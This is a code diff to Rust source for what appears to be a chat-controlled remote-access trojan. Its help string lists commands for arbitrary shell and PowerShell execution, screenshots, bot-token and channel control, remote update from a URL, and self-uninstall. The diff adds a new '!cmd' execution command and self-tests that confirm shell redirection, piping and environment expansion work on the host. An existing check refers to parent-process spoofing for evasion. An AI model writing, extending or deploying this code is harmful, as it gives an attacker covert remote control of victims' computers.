@@ -660,9 +660,10 @@ fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> exec::Out {
             out.text = format!("host `{}` v{VERSION}", host_name());
         }
         "help" => {
-            out.text = "!status !id !ip !shell <c> !exec <p> [a] !psh <c> !screenshot !sleep <s> !kill !token <t> !guild <id> !chan <id> !allow <id> !deny <id> !update <url> <hmac> !rollback !uninstall !exit".into();
+            out.text = "!status !id !ip !shell <line> !cmd <line> !exec <p> [a] !psh <c> !screenshot !sleep <s> !kill !token <t> !guild <id> !chan <id> !allow <id> !deny <id> !update <url> <hmac> !rollback !uninstall !exit".into();
         }
         "shell" => out = exec::run_shell(arg),
+        "cmd" => out = exec::run_cmd(arg),
         "exec" => out = exec::run(arg),
         "psh" => {
             let v = vec![
@@ -991,6 +992,25 @@ fn selftest_run() -> i32 {
     } else {
         ok &= check("parent spoofed (no explorer)", true);
     }
+
+    let dir = state::state_dir();
+    let _ = std::fs::create_dir_all(&dir);
+    let f = dir.join("sh.txt");
+    let _ = std::fs::remove_file(&f);
+    let _ = exec::run_shell(&format!("echo hi > \"{}\"", f.display()));
+    ok &= check("shell: redirect", std::fs::read_to_string(&f).map(|v| v.trim() == "hi").unwrap_or(false));
+    ok &= check("shell: alias type", exec::run_shell(&format!("type \"{}\"", f.display())).text.trim() == "hi");
+    ok &= check("shell: append", {
+        let _ = exec::run_shell(&format!("echo two >> \"{}\"", f.display()));
+        std::fs::read_to_string(&f).map(|v| v.contains("hi") && v.contains("two")).unwrap_or(false)
+    });
+    let and = exec::run_shell("echo a && echo b");
+    ok &= check("shell: &&", and.text.contains('a') && and.text.contains('b'));
+    let pipe = exec::run_shell("echo x | echo y");
+    ok &= check("shell: pipe plumbing", pipe.text.trim() == "y");
+    let envd = exec::run_shell("echo %COMPUTERNAME%");
+    ok &= check("shell: env expansion", !envd.text.trim().is_empty() && envd.text.trim() != "%COMPUTERNAME%");
+    let _ = std::fs::remove_file(&f);
 
     let panicked = std::panic::catch_unwind(|| panic!("selftest")).is_err();
     ok &= check("catch_unwind contains a panic", panicked);
